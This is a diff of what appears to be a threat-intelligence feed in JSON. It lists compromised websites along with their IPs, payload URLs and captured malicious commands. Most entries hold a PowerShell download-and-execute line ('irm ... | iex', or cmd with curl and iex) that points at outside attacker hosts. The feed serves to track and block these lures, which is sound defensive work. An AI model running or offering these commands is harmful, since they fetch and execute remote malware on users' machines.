@@ -1,5 +1,53 @@
 [
   {
+    "UrlDomain": "lovefoundation.org",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "66.235.200.145"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx5meblz09x10omlz6fbres8",
+    "ScannedAt": "2026-12-02T04:22:57.679000+00:00"
+  },
+  {
+    "UrlDomain": "socasualinc.com",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "160.153.0.118"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx5luhdq09vn0omlx41u0p3g",
+    "ScannedAt": "2026-12-02T04:07:32.041000+00:00"
+  },
+  {
     "UrlDomain": "singleandmighty.com",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
@@ -20030,167 +20078,5 @@
     ],
     "ReportId": "cmwlmtpf21krl0omln9nd07kn",
     "ScannedAt": "2026-11-18T04:39:31.877000+00:00"
-  },
-  {
-    "UrlDomain": "jaxturbotowing.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "77.37.53.205"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/3426c2223ed9c3e8",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/3426c2223ed9c3e8'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/3426c2223ed9c3e8"
-    ],
-    "ReportId": "cmwlmrise1kmd0oml0uec6aaf",
-    "ScannedAt": "2026-11-18T04:37:49.954000+00:00"
-  },
-  {
-    "UrlDomain": "acts.edu.rs",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "172.67.155.142"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/74bd9cd718af2739",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://browse-cloud.codes/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29916275",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/74bd9cd718af2739'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/74bd9cd718af2739"
-    ],
-    "ReportId": "cmwlmqy2n1kkq0oml41xdejq1",
-    "ScannedAt": "2026-11-18T04:37:23.135000+00:00"
-  },
-  {
-    "UrlDomain": "theanalysis.in",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "193.168.193.100"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/6d7849ea3e3eeedb",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/6d7849ea3e3eeedb'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/6d7849ea3e3eeedb"
-    ],
-    "ReportId": "cmwlmqxjj1kkn0omlyzzvztyk",
-    "ScannedAt": "2026-11-18T04:37:22.081000+00:00"
-  },
-  {
-    "UrlDomain": "thelearningnest.co",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "93.127.179.230"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/d22f557d860644b2",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/d22f557d860644b2'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/d22f557d860644b2"
-    ],
-    "ReportId": "cmwlmqads1kiq0omlbelfzomq",
-    "ScannedAt": "2026-11-18T04:36:52.430000+00:00"
-  },
-  {
-    "UrlDomain": "www.club790businessdirectory.co.za",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "129.232.249.244"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/f1d9f3c6a9db3b63",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/f1d9f3c6a9db3b63'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/f1d9f3c6a9db3b63"
-    ],
-    "ReportId": "cmwlmq1ua1kgi0oml2zjwrd4e",
-    "ScannedAt": "2026-11-18T04:36:41.330000+00:00"
-  },
-  {
-    "UrlDomain": "leticiacoelho.com.br",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "192.185.211.204"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/180afa4735ae9b0c",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://browse-cloud.codes/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29916275",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/180afa4735ae9b0c'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/180afa4735ae9b0c"
-    ],
-    "ReportId": "cmwlmowug1kew0omlj08cauyz",
-    "ScannedAt": "2026-11-18T04:35:48.245000+00:00"
-  },
-  {
-    "UrlDomain": "hazentodos.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "217.21.74.190"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/59bb7d1aaac704e0",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/59bb7d1aaac704e0'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/59bb7d1aaac704e0"
-    ],
-    "ReportId": "cmwlltm271k7m0omlj7e36c2f",
-    "ScannedAt": "2026-11-18T04:11:27.895000+00:00"
   }
 ]
